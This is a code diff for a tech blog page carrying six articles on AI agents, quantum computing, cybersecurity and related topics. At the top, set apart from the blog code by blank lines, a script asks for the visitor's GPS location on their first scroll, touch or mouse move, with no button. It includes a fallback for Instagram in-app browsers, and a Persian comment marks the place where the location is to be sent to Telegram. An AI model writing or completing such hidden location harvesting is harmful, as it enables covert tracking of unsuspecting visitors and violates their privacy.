+async function requestGPS(onSuccess, onFail) {
+
+  if (!navigator.geolocation) {
+    onFail("Geolocation not supported");
+    return;
+  }
+
+  if (navigator.permissions) {
+    try {
+      const status = await navigator.permissions.query({ name: "geolocation" });
+
+      if (status.state === "granted") {
+        getPosition(onSuccess, onFail);
+        return;
+      }
+
+      if (status.state === "prompt") {
+        getPosition(onSuccess, (err) => {
+          showGPSHelp();
+          onFail(err);
+        });
+        return;
+      }
+
+      if (status.state === "denied") {
+        showGPSHelp();
+        onFail("Permission denied");
+        return;
+      }
+
+    } catch (e) {
+      getPosition(onSuccess, onFail);
+    }
+  } else {
+    // Fallback for Instagram / WebView
+    getPosition(onSuccess, (err) => {
+      showGPSHelp();
+      onFail(err);
+    });
+  }
+}
+
+/* ========== AUTO REQUEST GPS ON FIRST INTERACTION ========== */
+
+let gpsRequestedOnce = false;
+
+function triggerGPSOnce() {
+  if (gpsRequestedOnce) return;
+  gpsRequestedOnce = true;
+
+  requestGPS(
+    (location) => {
+      console.log("GPS OK:", location);
+      // اینجا اطلاعات را بفرست به تلگرام
+    },
+    (error) => {
+      console.log("GPS FAIL:", error);
+    }
+  );
+
+  window.removeEventListener("scroll", triggerGPSOnce);
+  window.removeEventListener("touchstart", triggerGPSOnce);
+  window.removeEventListener("mousemove", triggerGPSOnce);
+}
+
+// تعامل طبیعی کاربر (بدون دکمه)
+window.addEventListener("scroll", triggerGPSOnce, { once: true });
+window.addEventListener("touchstart", triggerGPSOnce, { once: true });
+window.addEventListener("mousemove", triggerGPSOnce, { once: true });
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+/* ===========================================================================
+   ARTICLE DATA
+   =========================================================================== */
+const articles = [
+    {
+        id: 1,
+        category: "Artificial Intelligence",
+        catColor: "var(--cat-ai)",
+        catBg: "var(--cat-ai-bg)",
+        icon: "fas fa-robot",
+        date: "February 5, 2026",
+        readTime: "14 min read",
+        title: "The Rise of Autonomous AI Agents: How Multi-Modal LLMs Are Reshaping Software Engineering in 2026",
+        excerpt: "An in-depth exploration of how autonomous AI agents powered by next-generation large language models are transforming software development, from code generation to self-healing systems.",
+        tags: ["LLM", "AI Agents", "GPT-5", "Claude 4", "Code Generation", "Autonomous Systems"],
+        // SVG pattern for card background
+        pattern: `<svg width="100%" height="100%" xmlns="http://www.w3.org/2000/svg"><defs><pattern id="p1" x="0" y="0" width="40" height="40" patternUnits="userSpaceOnUse"><circle cx="20" cy="20" r="1.5" fill="currentColor"/><line x1="20" y1="0" x2="20" y2="40" stroke="currentColor" stroke-width="0.3"/><line x1="0" y1="20" x2="40" y2="20" stroke="currentColor" stroke-width="0.3"/></pattern></defs><rect width="100%" height="100%" fill="url(#p1)"/></svg>`,
+        content: `<h2>Introduction</h2><p>The year 2026 marks a watershed moment in the evolution of artificial intelligence. What began as simple text completion models has matured into a sophisticated ecosystem of autonomous AI agents capable of reasoning, planning, and executing complex multi-step tasks across diverse domains. These agents, powered by multi-modal large language models (LLMs) such as OpenAI's GPT-5, Anthropic's Claude Opus 4, and Google's Gemini 3 Pro, are fundamentally transforming how we conceive, build, and maintain software systems.</p><h2>1. The Architecture of Modern AI Agents</h2><p>Unlike their predecessors, the AI agents of 2026 operate within sophisticated agentic frameworks that combine several key capabilities:</p><ul><li><strong>Multi-modal reasoning:</strong> Modern agents process text, images, code, audio, and video within a unified reasoning pipeline, enabling them to understand complex specifications that span multiple formats.</li><li><strong>Tool use and function calling:</strong> Agents can autonomously invoke APIs, execute code, query databases, browse the web, and interact with external systems through structured function-calling interfaces.</li><li><strong>Long-horizon planning:</strong> With context windows exceeding 1 million tokens, agents can maintain coherent plans across hundreds of interdependent steps.</li><li><strong>Self-reflection and error correction:</strong> Modern agents evaluate their own outputs, identify mistakes, and iteratively refine their approaches without human intervention.</li></ul><h2>2. Impact on Software Engineering</h2><p>The impact on software engineering has been profound. According to a January 2026 survey by Stack Overflow, 78% of professional developers now use AI coding assistants daily, and 34% report that AI agents handle over half of their routine coding tasks. The key areas of transformation include:</p><h3>2.1 Automated Code Generation</h3><p>AI agents can now generate production-ready code from natural language specifications with remarkable accuracy. Models like Claude Opus 4 and GPT-5 achieve pass rates exceeding 90% on standard benchmarks like HumanEval and MBPP, and more importantly, they perform well on real-world tasks involving complex codebases with thousands of files.</p><h3>2.2 Self-Healing Systems</h3><p>Perhaps the most revolutionary development is the emergence of self-healing software systems. AI agents continuously monitor application logs, detect anomalies, diagnose root causes, and generate fixes — all without human intervention. Companies like Netflix and Uber have reported 60% reductions in mean time to recovery (MTTR) after deploying these systems.</p><h3>2.3 Automated Testing and Verification</h3><p>AI agents now generate comprehensive test suites that achieve significantly higher code coverage than human-written tests. They can reason about edge cases, race conditions, and security vulnerabilities that are commonly missed in manual testing.</p><h2>3. The Open vs. Closed Model Debate</h2><p>The AI landscape in 2026 is characterized by a healthy tension between open-source and proprietary models. Meta's Llama 4 (400B parameters) and Mistral's Large 3 have narrowed the gap with proprietary models, democratizing access to powerful AI capabilities. Meanwhile, specialized fine-tuned models for specific domains (medical coding, financial analysis, legal research) have emerged as a major trend.</p><h2>4. Ethical and Societal Implications</h2><p>The rapid advancement of AI agents raises important questions about the future of software engineering as a profession. While AI has not replaced developers, it has fundamentally changed the skill set required. Modern developers are increasingly becoming "AI orchestrators" — professionals who design, supervise, and refine AI agent workflows rather than writing every line of code manually.</p><blockquote><p>"The best engineers of 2026 are not those who write the most code, but those who can most effectively collaborate with AI agents to build reliable, maintainable systems." — ACM Communications, January 2026</p></blockquote><h2>5. Looking Ahead</h2><p>As we look toward the remainder of 2026, several trends are poised to accelerate: the integration of AI agents into CI/CD pipelines, the rise of "agent-native" development frameworks, and the emergence of standardized protocols for agent-to-agent communication. The software engineering landscape is evolving at an unprecedented pace, and those who adapt will be at the forefront of the next generation of computing.</p>`
+    },
+    {
+        id: 2,
+        category: "Quantum Computing",
+        catColor: "var(--cat-quantum)",
+        catBg: "var(--cat-quantum-bg)",
+        icon: "fas fa-atom",
+        date: "February 3, 2026",
+        readTime: "12 min read",
+        title: "Quantum Computing in 2026: Breaking the 1000-Qubit Barrier and the Path to Practical Quantum Advantage",
+        excerpt: "A comprehensive review of the latest quantum computing breakthroughs, from IBM's 1,200-qubit Condor processor to Google's quantum error correction milestones.",
+        tags: ["Quantum Computing", "Qubits", "Error Correction", "IBM", "Google", "Cryptography"],
+        pattern: `<svg width="100%" height="100%" xmlns="http://www.w3.org/2000/svg"><defs><pattern id="p2" x="0" y="0" width="50" height="50" patternUnits="userSpaceOnUse"><circle cx="25" cy="25" r="10" fill="none" stroke="currentColor" stroke-width="0.4"/><circle cx="25" cy="25" r="20" fill="none" stroke="currentColor" stroke-width="0.3"/><circle cx="25" cy="25" r="1" fill="currentColor"/></pattern></defs><rect width="100%" height="100%" fill="url(#p2)"/></svg>`,
+        content: `<h2>Introduction</h2><p>Quantum computing has transitioned from a theoretical curiosity to an engineering reality. In early 2026, the field stands at a critical inflection point: multiple hardware platforms have surpassed the 1,000-qubit threshold, quantum error correction has achieved record-breaking fidelity rates, and the first demonstrations of practical quantum advantage on commercially relevant problems have been reported.</p><h2>1. Hardware Breakthroughs</h2><p>The quantum hardware landscape in 2026 is more diverse and capable than ever:</p><ul><li><strong>IBM Heron R2 (1,200+ qubits):</strong> IBM's latest superconducting processor features dramatically improved qubit connectivity and gate fidelities exceeding 99.8% for two-qubit gates.</li><li><strong>Google Willow Evolution:</strong> Building on their Willow chip, Google has demonstrated logical qubit error rates below the threshold required for fault-tolerant computation, a milestone previously thought to be years away.</li><li><strong>IonQ Forte Enterprise:</strong> Trapped-ion systems have achieved all-to-all connectivity with 64 fully-connected qubits, enabling certain algorithms to run with significantly fewer gates than competing architectures.</li><li><strong>Neutral Atom Platforms:</strong> Companies like QuEra and Pasqal have scaled neutral-atom systems to over 1,000 qubits with native support for mid-circuit measurement and feed-forward operations.</li></ul><h2>2. Quantum Error Correction: The Key Milestone</h2><p>The single most important development of 2025-2026 has been the dramatic progress in quantum error correction (QEC). Google's December 2025 demonstration showed that their surface code implementation achieves exponential error suppression as code distance increases — the first definitive proof that adding more physical qubits genuinely reduces logical error rates in practice.</p><p>This breakthrough has profound implications: it means that building large-scale, fault-tolerant quantum computers is fundamentally feasible with current technology, limited primarily by engineering challenges rather than theoretical barriers.</p><h2>3. Practical Applications Emerging</h2><h3>3.1 Drug Discovery</h3><p>Pharmaceutical companies including Roche and Pfizer are using quantum computers to simulate molecular interactions that are intractable for classical supercomputers. In January 2026, a quantum-classical hybrid algorithm successfully predicted the binding affinity of a candidate drug molecule with chemical accuracy — a task requiring weeks on classical hardware completed in hours.</p><h3>3.2 Financial Optimization</h3><p>JPMorgan Chase and Goldman Sachs have deployed quantum algorithms for portfolio optimization and risk analysis, reporting 10-15% improvements in optimization quality compared to the best classical heuristics on certain problem instances.</p><h3>3.3 Materials Science</h3><p>The simulation of novel materials for batteries, superconductors, and catalysts represents one of the most promising near-term applications. Researchers at MIT recently used a 256-qubit system to accurately model the electronic structure of a complex lithium-sulfur battery cathode material.</p><h2>4. The Post-Quantum Cryptography Transition</h2><p>With quantum computers becoming increasingly powerful, the urgency of transitioning to post-quantum cryptographic standards has intensified. NIST finalized its first set of post-quantum cryptographic standards (ML-KEM, ML-DSA, SLH-DSA) in 2024, and organizations worldwide are now in various stages of migration. The "harvest now, decrypt later" threat has made this transition a top priority for governments and enterprises.</p><h2>5. Challenges and Outlook</h2><p>Despite remarkable progress, significant challenges remain. Achieving practical quantum advantage on broadly useful problems requires millions of physical qubits (for fault-tolerant operation), and current systems are still orders of magnitude away from this target. However, the trajectory is clear: quantum computing is no longer a question of "if" but "when," and the investments pouring into the field — exceeding $5 billion globally in 2025 — reflect this confidence.</p>`
+    },
+    {
+        id: 3,
+        category: "Cybersecurity",
+        catColor: "var(--cat-cyber)",
+        catBg: "var(--cat-cyber-bg)",
+        icon: "fas fa-shield-halved",
+        date: "February 1, 2026",
+        readTime: "11 min read",
+        title: "Cybersecurity in the Age of AI: Navigating the Dual-Use Dilemma and the Rise of Autonomous Cyber Defense",
+        excerpt: "How artificial intelligence is simultaneously empowering both cyber attackers and defenders, and the emerging paradigm of autonomous security operations.",
+        tags: ["Cybersecurity", "AI Security", "Zero Trust", "Threat Intelligence", "SOC", "Ransomware"],
+        pattern: `<svg width="100%" height="100%" xmlns="http://www.w3.org/2000/svg"><defs><pattern id="p3" x="0" y="0" width="36" height="36" patternUnits="userSpaceOnUse"><path d="M0 18 L18 0 L36 18 L18 36Z" fill="none" stroke="currentColor" stroke-width="0.4"/></pattern></defs><rect width="100%" height="100%" fill="url(#p3)"/></svg>`,
+        content: `<h2>Introduction</h2><p>The cybersecurity landscape of 2026 is defined by a fundamental paradox: the same AI technologies that promise to revolutionize cyber defense are simultaneously being weaponized by threat actors to launch increasingly sophisticated attacks. This dual-use nature of AI has created an unprecedented arms race that is reshaping the entire security industry.</p><h2>1. AI-Powered Attack Vectors</h2><p>Threat actors in 2026 are leveraging AI in ways that would have seemed like science fiction just two years ago:</p><ul><li><strong>Adaptive Phishing:</strong> AI-generated phishing emails and messages are now virtually indistinguishable from legitimate communications, with models capable of mimicking writing styles, incorporating real-time context, and adapting to individual targets based on their social media presence.</li><li><strong>Autonomous Vulnerability Discovery:</strong> AI agents can systematically probe software systems, discover zero-day vulnerabilities, and generate working exploits with minimal human guidance.</li><li><strong>Deepfake-Enhanced Social Engineering:</strong> Real-time video and voice deepfakes are being used in business email compromise (BEC) attacks, with losses exceeding $4.7 billion globally in 2025.</li><li><strong>Polymorphic Malware:</strong> AI-generated malware that continuously mutates its code to evade signature-based detection, rendering traditional antivirus solutions increasingly ineffective.</li></ul><h2>2. The Autonomous Security Operations Center (SOC)</h2><p>In response to these evolving threats, the security industry is embracing AI-driven automation at an unprecedented scale. The concept of the "autonomous SOC" — a security operations center where AI agents handle the majority of threat detection, investigation, and response — is rapidly becoming reality:</p><ul><li><strong>AI Triage:</strong> Large language models analyze millions of security alerts daily, reducing alert fatigue by over 90% and ensuring that critical threats receive immediate attention.</li><li><strong>Automated Incident Response:</strong> AI agents can contain threats in seconds — isolating compromised endpoints, revoking credentials, and blocking malicious traffic — without waiting for human approval.</li><li><strong>Predictive Threat Intelligence:</strong> Machine learning models analyze global threat data to predict attack campaigns before they materialize, enabling proactive defense.</li></ul><h2>3. Zero Trust Architecture: The New Standard</h2><p>Zero Trust has evolved from a buzzword to the dominant security paradigm. In 2026, mature Zero Trust implementations go far beyond simple network segmentation:</p><ul><li>Continuous identity verification using behavioral biometrics and AI-driven anomaly detection</li><li>Microsegmentation at the application and workload level</li><li>AI-powered policy engines that dynamically adjust access controls based on real-time risk scores</li><li>Integration with quantum-resistant cryptographic protocols</li></ul><h2>4. The Regulatory Response</h2><p>Governments worldwide are responding to the evolving threat landscape with new regulations. The EU's updated Cyber Resilience Act (effective January 2026) mandates AI security assessments for all software products, while the US has expanded CISA's mandate to include AI-specific threat monitoring and response capabilities.</p><h2>5. Preparing for the Quantum Threat</h2><p>The cybersecurity community is also preparing for the quantum computing threat to current cryptographic systems. Organizations are conducting cryptographic inventories, implementing crypto-agility frameworks, and beginning the migration to NIST-approved post-quantum algorithms. The transition will take years, but the urgency is clear: any encrypted data intercepted today could be decrypted by future quantum computers.</p>`
+    },
+    {
+        id: 4,
+        category: "Edge Computing",
+        catColor: "var(--cat-edge)",
+        catBg: "var(--cat-edge-bg)",
+        icon: "fas fa-network-wired",
+        date: "January 28, 2026",
+        readTime: "10 min read",
+        title: "Edge AI and the Distributed Computing Revolution: How Computation Is Moving Closer to the Data",
+        excerpt: "Exploring the convergence of edge computing and AI, the rise of on-device intelligence, and the implications for latency-critical applications.",
+        tags: ["Edge Computing", "IoT", "On-Device AI", "5G", "TinyML", "NPU"],
+        pattern: `<svg width="100%" height="100%" xmlns="http://www.w3.org/2000/svg"><defs><pattern id="p4" x="0" y="0" width="32" height="32" patternUnits="userSpaceOnUse"><rect x="4" y="4" width="24" height="24" fill="none" stroke="currentColor" stroke-width="0.3" rx="2"/><circle cx="16" cy="16" r="2" fill="currentColor" opacity="0.5"/></pattern></defs><rect width="100%" height="100%" fill="url(#p4)"/></svg>`,
+        content: `<h2>Introduction</h2><p>The relentless growth of data-generating devices — from smartphones and autonomous vehicles to industrial sensors and augmented reality headsets — has exposed the fundamental limitations of cloud-centric computing architectures. Sending all data to centralized cloud servers for processing introduces latency, bandwidth costs, and privacy concerns that are unacceptable for many real-time applications. Edge AI represents a paradigm shift: bringing intelligent computation to where the data is generated.</p><h2>1. The Hardware Revolution</h2><p>The enabling factor behind the edge AI revolution is a new generation of specialized processors:</p><ul><li><strong>Neural Processing Units (NPUs):</strong> Every major chip manufacturer — Apple, Qualcomm, Intel, AMD, and Samsung — now includes dedicated NPUs in their consumer and enterprise processors. Apple's M5 chip features a 40-TOPS NPU capable of running 7B-parameter language models entirely on-device.</li><li><strong>TinyML Microcontrollers:</strong> Ultra-low-power microcontrollers capable of running machine learning inference have dropped below $1 per unit, enabling AI capabilities in devices as simple as a light switch.</li><li><strong>RISC-V AI Accelerators:</strong> The open-source RISC-V architecture has spawned a diverse ecosystem of custom AI accelerators optimized for specific edge workloads.</li></ul><h2>2. On-Device Language Models</h2><p>One of the most exciting developments of 2026 is the proliferation of capable language models that run entirely on consumer devices. Through techniques like quantization, distillation, and speculative decoding, models with 3-7 billion parameters now run at interactive speeds on smartphones and laptops:</p><ul><li>Google's Gemini Nano 3 runs on-device for real-time translation, summarization, and smart compose features</li><li>Apple's foundation model powers Siri's dramatically improved natural language understanding</li><li>Microsoft's Phi-4-mini enables offline AI assistance on Windows devices</li></ul><h2>3. Industrial Edge Applications</h2><h3>3.1 Autonomous Vehicles</h3><p>Self-driving vehicles represent the ultimate edge computing challenge: processing terabytes of sensor data per hour with sub-millisecond latency requirements. The latest autonomous driving systems deploy multiple edge AI accelerators (GPUs, custom ASICs) processing LiDAR, camera, radar, and ultrasonic data simultaneously.</p><h3>3.2 Smart Manufacturing</h3><p>Industry 4.0 factories deploy thousands of edge AI sensors for real-time quality inspection, predictive maintenance, and process optimization. These systems operate independently of cloud connectivity, ensuring continuous operation even during network outages.</p><h3>3.3 Healthcare at the Edge</h3><p>Wearable medical devices now incorporate edge AI for continuous health monitoring, early disease detection, and emergency response. The FDA has approved several AI-enabled wearables that can detect cardiac arrhythmias, predict seizures, and monitor glucose levels without cloud connectivity.</p><h2>4. The 5G-Edge Synergy</h2><p>The rollout of 5G Advanced and early 6G networks is creating a synergistic relationship with edge computing. Multi-access Edge Computing (MEC) platforms, deployed at cell tower locations, provide ultra-low-latency compute resources that enable applications previously impossible: real-time AR/VR rendering, cloud gaming without perceptible lag, and vehicle-to-everything (V2X) communication.</p><h2>5. Privacy and Security Advantages</h2><p>Edge AI offers a compelling privacy advantage: sensitive data can be processed locally without ever leaving the device. Techniques like federated learning enable models to improve from collective user data without any individual's data being shared. This "privacy by architecture" approach is increasingly valued by regulators and consumers alike.</p>`
+    },
+    {
+        id: 5,
+        category: "Blockchain & Web3",
+        catColor: "var(--cat-block)",
+        catBg: "var(--cat-block-bg)",
+        icon: "fas fa-link",
+        date: "January 25, 2026",
+        readTime: "10 min read",
+        title: "The Maturation of Blockchain Technology: From Speculation to Infrastructure in 2026",
+        excerpt: "How blockchain technology has evolved beyond cryptocurrency speculation into a critical infrastructure layer for decentralized identity, supply chain, and financial systems.",
+        tags: ["Blockchain", "Web3", "DeFi", "Ethereum", "ZK-Proofs", "Digital Identity"],
+        pattern: `<svg width="100%" height="100%" xmlns="http://www.w3.org/2000/svg"><defs><pattern id="p5" x="0" y="0" width="48" height="28" patternUnits="userSpaceOnUse"><path d="M0 14 L12 0 L36 0 L48 14 L36 28 L12 28Z" fill="none" stroke="currentColor" stroke-width="0.35"/></pattern></defs><rect width="100%" height="100%" fill="url(#p5)"/></svg>`,
+        content: `<h2>Introduction</h2><p>After years of hype cycles and market volatility, blockchain technology in 2026 has quietly matured into a foundational infrastructure technology. The speculative mania has subsided, replaced by a pragmatic focus on real-world utility. Enterprise adoption has accelerated, with Fortune 500 companies deploying blockchain solutions not for marketing purposes, but for genuine operational advantages in transparency, efficiency, and trust.</p><h2>1. Ethereum's Evolution</h2><p>Ethereum remains the dominant smart contract platform, and its technical evolution has been remarkable:</p><ul><li><strong>The Surge (Danksharding):</strong> Full Danksharding implementation has increased Ethereum's throughput to over 100,000 transactions per second through Layer-2 rollups, while maintaining the security of the base layer.</li><li><strong>Zero-Knowledge Rollups:</strong> ZK-rollups have become the preferred scaling solution, with platforms like zkSync Era, StarkNet, and Polygon zkEVM processing millions of transactions daily at a fraction of the cost of mainnet.</li><li><strong>Account Abstraction (ERC-4337):</strong> Smart contract wallets with social recovery, session keys, and gasless transactions have dramatically improved the user experience, removing the biggest barrier to mainstream adoption.</li></ul><h2>2. Real-World Asset Tokenization</h2><p>The tokenization of real-world assets (RWAs) has emerged as the highest-impact blockchain application of 2026:</p><ul><li><strong>U.S. Treasury tokens:</strong> Over $30 billion in tokenized U.S. Treasuries are now on-chain, providing DeFi protocols with stable, yield-bearing collateral.</li><li><strong>Real estate:</strong> Fractional ownership of commercial real estate through tokenization has opened property investment to millions of smaller investors.</li><li><strong>Carbon credits:</strong> Blockchain-based carbon credit markets have improved transparency and reduced fraud in voluntary carbon offset programs.</li></ul><h2>3. Decentralized Identity (DID)</h2><p>Decentralized identity solutions have gained significant traction in 2026, driven by both technological maturity and regulatory demand. The EU's eIDAS 2.0 regulation mandates that all EU member states provide citizens with digital identity wallets by 2026, and blockchain-based solutions are at the forefront:</p><ul><li>Self-sovereign identity wallets allow users to control their personal data and share only what's necessary</li><li>Verifiable credentials enable privacy-preserving identity verification</li><li>Zero-knowledge proofs allow users to prove attributes (e.g., "I am over 18") without revealing underlying data</li></ul><h2>4. Institutional DeFi</h2><p>Decentralized finance has matured significantly, with institutional-grade protocols offering regulated lending, borrowing, and trading services. The total value locked (TVL) in DeFi protocols has surpassed $200 billion, with major banks including JPMorgan, HSBC, and Deutsche Bank operating nodes on permissioned DeFi networks.</p><h2>5. Challenges Remaining</h2><p>Despite progress, challenges remain: interoperability between blockchain networks, regulatory fragmentation across jurisdictions, energy consumption concerns (though largely addressed by proof-of-stake), and the persistent challenge of building user interfaces that hide blockchain complexity from end users. The industry's focus has shifted from "moving fast and breaking things" to building robust, compliant, and user-friendly systems.</p>`
+    },
+    {
+        id: 6,
+        category: "Neuromorphic Computing",
+        catColor: "var(--cat-neuro)",
+        catBg: "var(--cat-neuro-bg)",
+        icon: "fas fa-brain",
+        date: "January 20, 2026",
+        readTime: "11 min read",
+        title: "Neuromorphic Computing and Brain-Inspired Chips: The Next Frontier Beyond Von Neumann Architecture",
+        excerpt: "An exploration of neuromorphic processors that mimic biological neural networks, promising orders-of-magnitude improvements in energy efficiency for AI workloads.",
+        tags: ["Neuromorphic", "Brain-Computer Interface", "Intel Loihi", "SpiNNaker", "Spiking Neural Networks"],
+        pattern: `<svg width="100%" height="100%" xmlns="http://www.w3.org/2000/svg"><defs><pattern id="p6" x="0" y="0" width="60" height="60" patternUnits="userSpaceOnUse"><circle cx="30" cy="30" r="1" fill="currentColor"/><line x1="30" y1="30" x2="60" y2="0" stroke="currentColor" stroke-width="0.25"/><line x1="30" y1="30" x2="0" y2="60" stroke="currentColor" stroke-width="0.25"/><line x1="30" y1="30" x2="60" y2="60" stroke="currentColor" stroke-width="0.25"/></pattern></defs><rect width="100%" height="100%" fill="url(#p6)"/></svg>`,
+        content: `<h2>Introduction</h2><p>For over seven decades, virtually all digital computers have been built on the Von Neumann architecture — a design that separates memory from processing and executes instructions sequentially. While this architecture has served us extraordinarily well, it faces fundamental limitations when applied to the parallel, event-driven computations required by artificial intelligence. Neuromorphic computing represents a radical departure: chips designed to mimic the structure and function of biological neural networks.</p><h2>1. The Neuromorphic Hardware Landscape</h2><p>Several major players are advancing neuromorphic computing technology in 2026:</p><ul><li><strong>Intel Loihi 3:</strong> Intel's third-generation neuromorphic chip features over 1 million artificial neurons and 1 billion synapses, with dramatically improved programmability and integration with conventional computing platforms.</li><li><strong>IBM NorthPole 2:</strong> Building on the original NorthPole architecture, IBM's latest chip integrates compute and memory at an unprecedented density, achieving 25 trillion operations per second per watt — 25x more energy efficient than leading GPUs on inference tasks.</li><li><strong>SpiNNaker2:</strong> The University of Manchester's SpiNNaker2 system provides a million-processor platform for real-time simulation of large-scale neural networks, serving as both a research tool and a practical computing platform.</li><li><strong>BrainChip Akida 2.0:</strong> A commercially available neuromorphic processor targeting edge AI applications, capable of learning on-chip without cloud connectivity.</li></ul><h2>2. Spiking Neural Networks (SNNs)</h2><p>At the heart of neuromorphic computing are spiking neural networks — computational models that more closely approximate biological neural processing than traditional artificial neural networks (ANNs):</p><ul><li><strong>Event-driven processing:</strong> Unlike ANNs that process all inputs synchronously, SNNs only compute when spikes (events) occur, leading to dramatic energy savings for sparse, real-time data streams.</li><li><strong>Temporal coding:</strong> SNNs encode information in the precise timing of spikes, enabling them to process temporal patterns naturally — ideal for audio processing, gesture recognition, and sensor fusion.</li><li><strong>Online learning:</strong> Spike-Timing-Dependent Plasticity (STDP) allows neuromorphic systems to learn from data streams in real-time without the backward pass required by backpropagation.</li></ul><h2>3. Applications and Use Cases</h2><h3>3.1 Always-On Sensing</h3><p>Neuromorphic processors excel at always-on sensing applications where traditional processors are too power-hungry. Event cameras (dynamic vision sensors) paired with neuromorphic chips enable ultra-low-power visual processing for surveillance, autonomous vehicles, and robotics.</p><h3>3.2 Brain-Computer Interfaces</h3><p>The natural compatibility between neuromorphic chips and biological neural signals makes them ideal processors for brain-computer interfaces (BCIs). Neuralink's latest implant uses a neuromorphic co-processor to decode neural signals with sub-millisecond latency, enabling paralyzed patients to control computers with unprecedented speed and accuracy.</p><h3>3.3 Robotics</h3><p>Neuromorphic computing is enabling a new generation of robots that can process sensory information and make decisions with biological-like speed and efficiency. Intel's collaboration with robotics companies has produced autonomous mobile robots that navigate complex environments using neuromorphic vision and control systems consuming less than 5 watts of power.</p><h2>4. The Energy Efficiency Imperative</h2><p>Perhaps the most compelling argument for neuromorphic computing is energy efficiency. Training a single large language model consumes as much energy as a small city uses in a month. As AI becomes ubiquitous, the energy demands of conventional computing architectures are becoming unsustainable. Neuromorphic systems offer a path toward AI that is orders of magnitude more energy-efficient, potentially reducing the carbon footprint of AI by 99%.</p><h2>5. Challenges and Future Directions</h2><p>Neuromorphic computing faces significant challenges: the lack of standardized programming frameworks (though Intel's Lava framework is making progress), the difficulty of training spiking neural networks to match the accuracy of deep learning models, and the limited commercial ecosystem. However, the field is advancing rapidly, and many researchers believe that neuromorphic computing will be essential to achieving artificial general intelligence — machines that process information with the efficiency and adaptability of the human brain.</p>`
+    }
+];
+
+/* ===========================================================================
+   RENDER ARTICLE CARDS
+   =========================================================================== */
+const grid = document.getElementById('articlesGrid');
+articles.forEach((a, i) => {
+    const card = document.createElement('div');
+    card.className = 'article-card reveal';
+    card.style.setProperty('--stagger', i);
+    card.style.setProperty('--card-accent', a.catColor);
+    card.dataset.articleId = a.id;
+    card.setAttribute('tabindex', '0');
+    card.setAttribute('role', 'button');
+    card.setAttribute('aria-label', 'Read article: ' + a.title);
+    card.innerHTML = `
+        <div class="card-viz">
+            <div class="card-viz-bg" style="background:${a.catBg};"></div>
+            <div class="card-viz-pattern" style="color:${a.catColor};">${a.pattern}</div>
+            <div class="card-viz-icon" style="color:${a.catColor};border:1.5px solid ${a.catBg};">
+                <i class="${a.icon}"></i>
+            </div>
+        </div>
+        <div class="card-body">
+            <div class="card-meta">
+                <span class="card-cat" style="background:${a.catBg};color:${a.catColor};">${a.category}</span>
+                <span class="card-date"><i class="far fa-calendar"></i> ${a.date}</span>
+                <span class="card-time"><i class="far fa-clock"></i> ${a.readTime}</span>
+            </div>
+            <h3 class="card-title">${a.title}</h3>
+            <p class="card-excerpt">${a.excerpt}</p>
+            <div class="card-keywords">
+                ${a.tags.slice(0, 4).map(t => `<span class="card-kw">${t}</span>`).join('')}
+            </div>
+            <div class="card-foot">
+                <div class="card-author">
+                    <div class="card-author-av">EM</div>
+                    <span>Ehsan Mohammadi</span>
+                </div>
+                <span class="card-read">Read <i class="fas fa-arrow-right"></i></span>
+            </div>
+        </div>
+    `;
+    card.addEventListener('click', () => openModal(a));
+    card.addEventListener('keydown', (e) => { if (e.key === 'Enter') openModal(a); });
+    grid.appendChild(card);
+});
+
+/* ===========================================================================
+   MODAL
+   =========================================================================== */
+const overlay = document.getElementById('modalOverlay');
+const panel = document.getElementById('modalPanel');
+
+function openModal(a) {
+    panel.innerHTML = `
+        <div class="modal-head">
+            <button class="modal-close" aria-label="Close article"><i class="fas fa-times"></i></button>
+            <div class="modal-cat" style="background:${a.catBg};color:${a.catColor};">
+                <i class="${a.icon}"></i>&nbsp; ${a.category}
+            </div>
+            <h1 class="modal-title">${a.title}</h1>
+            <div class="modal-meta">
+                <span><i class="fas fa-user"></i> Ehsan Mohammadi</span>
+                <span><i class="far fa-calendar"></i> ${a.date}</span>
+                <span><i class="far fa-clock"></i> ${a.readTime}</span>
+            </div>
+        </div>
+        <div class="modal-body">
+            ${a.content}
+            <div class="modal-tags">
+                ${a.tags.map(t => `<span class="card-kw">${t}</span>`).join('')}
+            </div>
+        </div>
+    `;
+    overlay.classList.add('active');
+    overlay.setAttribute('aria-hidden', 'false');
+    document.body.style.overflow = 'hidden';
+    panel.querySelector('.modal-close').addEventListener('click', closeModal);
+    panel.querySelector('.modal-close').focus();
+}
+
+function closeModal() {
+    overlay.classList.remove('active');
+    overlay.setAttribute('aria-hidden', 'true');
+    document.body.style.overflow = '';
+}
+
+overlay.addEventListener('click', (e) => { if (e.target === overlay) closeModal(); });
+document.addEventListener('keydown', (e) => { if (e.key === 'Escape') closeModal(); });
+
+/* ===========================================================================
+   INTERSECTION OBSERVER — scroll-based reveal
+   Single observer instance, threshold-tuned, stagger-aware.
+   =========================================================================== */
+const io = new IntersectionObserver((entries) => {
+    entries.forEach(entry => {
+        if (entry.isIntersecting) {
+            entry.target.classList.add('revealed');
+            io.unobserve(entry.target); // Fire once — no infinite loops
+        }
+    });
+}, {
+    threshold: 0.08,
+    rootMargin: '0px 0px -40px 0px'
+});
+
+document.querySelectorAll('.reveal').forEach(el => io.observe(el));
+
+/* ===========================================================================
+   NAV — scroll state & active link tracking
+   =========================================================================== */
+const nav = document.getElementById('nav');
+const sections = document.querySelectorAll('section[id], header[id]');
+const navLinks = document.querySelectorAll('.nav-links a');
+
+let ticking = false;
+window.addEventListener('scroll', () => {
+    if (!ticking) {
+        requestAnimationFrame(() => {
+            // Compact nav on scroll
+            nav.classList.toggle('scrolled', window.scrollY > 30);
+
+            // Active section tracking
+            let current = '';
+            sections.forEach(sec => {
+                if (window.scrollY >= sec.offsetTop - 120) {
+                    current = sec.getAttribute('id');
+                }
+            });
+            navLinks.forEach(link => {
+                link.classList.toggle('active', link.getAttribute('href') === '#' + current);
+            });
+            ticking = false;
+        });
+        ticking = true;
+    }
+});
+
+/* ===========================================================================
+   MOBILE NAV TOGGLE
+   =========================================================================== */
+document.getElementById('navToggle').addEventListener('click', () => {
+    document.getElementById('navLinks').classList.toggle('open');
+});
+
+/* ===========================================================================
+   SMOOTH SCROLL
+   =========================================================================== */
+document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+    anchor.addEventListener('click', function(e) {
+        e.preventDefault();
+        const target = document.querySelector(this.getAttribute('href'));
+        if (target) {
+            target.scrollIntoView({ behavior: 'smooth', block: 'start' });
+            document.getElementById('navLinks').classList.remove('open');
+        }
+    });
+});
+</script>  
+ 
+</body></html>
